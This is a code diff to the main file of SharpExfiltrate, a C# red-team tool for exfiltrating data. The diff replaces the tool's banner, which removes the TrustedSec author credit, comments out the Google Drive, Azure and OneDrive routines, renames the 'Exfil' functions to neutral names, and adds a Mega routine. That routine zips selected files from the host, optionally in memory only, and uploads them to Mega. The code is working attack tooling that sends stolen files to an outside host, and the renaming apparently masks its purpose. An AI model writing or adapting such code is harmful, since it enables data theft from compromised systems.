@@ -10,17 +10,29 @@ namespace SharpExfiltrate
     {
         public static void ShowBanner()
         {
-            Console.WriteLine(@"
-  __  _  _  __  ___ ___ _____   _____ _ _ _____ ___  __ _____ ___  
-/' _/| || |/  \| _ \ _,\ __\ \_/ / __| | |_   _| _ \/  \_   _| __| 
-`._`.| >< | /\ | v / v_/ _| > , <| _|| | |_| | | v / /\ || | | _|  
-|___/|_||_|_||_|_|_\_| |___/_/ \_\_| |_|___|_| |_|_\_||_||_| |___| 
-@Flangvik - TrustedSec
-                ");
+            Console.WriteLine(@"                    
+                        _ooOoo_
+                       o8888888o
+                       88"" . ""88
+                       (| -_- |)
+                       O\  =  /O
+                    ____/`---'\____
+                  .'  \\|     |//  `.
+                 /  \\|||  :  |||//  \
+                /  _||||| -:- |||||_  \
+                |   | \\\  -  /'| |   |
+                | \_|  `\`---'//  |_/ |
+                \  .-\__ `-. -'__/-.  /
+              ___`. .'  /--.--\  `. .'___
+           ."""" '<  `.___\_<|>_/___.' _> \"""".
+          | | :  `- \`. ;`. _/; .'/ /  .' ; |
+          \  \ `-.   \_\_`. _.'_/_/  -' _.' /
+===========`-.`___`-.__\ \___  /__.-'_.'_.-'================
+                        `=--=-'");
 
         }
-
-        public static async Task<int> GoogleDriveExfil(GoogleDriveOptions googleDriveOptions)
+        /*
+        public static async Task<int> RunGoogleDrive(GoogleDriveOptions googleDriveOptions)
         {
             var fileHandlingModule = new FileHandling(googleDriveOptions.FilePath, googleDriveOptions.FileSize, googleDriveOptions.FileExtensions, googleDriveOptions.MemoryOnly);
 
@@ -30,7 +42,7 @@ namespace SharpExfiltrate
 
             if (zipFileData.entryCount == 0)
             {
-                Console.WriteLine("[+] No files compressed, check your size and extension filter!");
+                Console.WriteLine("[+] No files compressed, check size and extension filter!");
                 return 0;
             }
 
@@ -41,7 +53,7 @@ namespace SharpExfiltrate
         }
 
 
-        public static async Task<int> AzureStorageExfil(AzureStorageOptions azureStorageOptions)
+        public static async Task<int> RunAzureStorage(AzureStorageOptions azureStorageOptions)
         {
             var fileHandlingModule = new FileHandling(azureStorageOptions.FilePath, azureStorageOptions.FileSize, azureStorageOptions.FileExtensions, azureStorageOptions.MemoryOnly);
 
@@ -61,7 +73,7 @@ namespace SharpExfiltrate
 
         }
 
-        public static async Task<int> OneDriveExfil(OneDriveOptions oneDriveOptions)
+        public static async Task<int> RunOneDrive(OneDriveOptions oneDriveOptions)
         {
 
             var fileHandlingModule = new FileHandling(oneDriveOptions.FilePath, oneDriveOptions.FileSize, oneDriveOptions.FileExtensions, oneDriveOptions.MemoryOnly);
@@ -79,19 +91,29 @@ namespace SharpExfiltrate
 
             return 0;
         }
-
+        */
+        public static async Task<int> RunMega(MegaOptions megaOptions)
+        {
+            var fileHandlingModule = new FileHandling(megaOptions.FilePath, megaOptions.FileSize, megaOptions.FileExtensions, megaOptions.MemoryOnly);
+            var megaModule = new Mega(megaOptions);
+            var zipFileData = fileHandlingModule.PrepareZipFile();
+            if (zipFileData.entryCount == 0)
+            {
+                Console.WriteLine("[+] No files compressed, check your size and extension filter!");
+                return 0;
+            }
+            await megaModule.UploadFile(zipFileData.zipStream, zipFileData.newFileName);
+            return 0;
+        }
         public static void Main(string[] args)
         {
 
             ShowBanner();
-            CommandLine.Parser.Default.ParseArguments<OneDriveOptions, GoogleDriveOptions, AzureStorageOptions>(args)
-              .MapResult(
-                
-                (OneDriveOptions opts) => OneDriveExfil(opts).GetAwaiter().GetResult(),
-              //  (DropBoxOptions opts) => DropBoxExfil(opts).GetAwaiter().GetResult(),
-                (GoogleDriveOptions opts) => GoogleDriveExfil(opts).GetAwaiter().GetResult(),
-                (AzureStorageOptions opts) => AzureStorageExfil(opts).GetAwaiter().GetResult(),
-                errs => 1);
+            CommandLine.Parser.Default.ParseArguments< MegaOptions>(args).MapResult(
+               // (OneDriveOptions opts) => RunOneDrive(opts).GetAwaiter().GetResult(),
+               // (GoogleDriveOptions opts) => RunGoogleDrive(opts).GetAwaiter().GetResult(),
+               // (AzureStorageOptions opts) => RunAzureStorage(opts).GetAwaiter().GetResult(),
+                (MegaOptions opts) => RunMega(opts).GetAwaiter().GetResult(), errs => 1);
         }
     }
 }
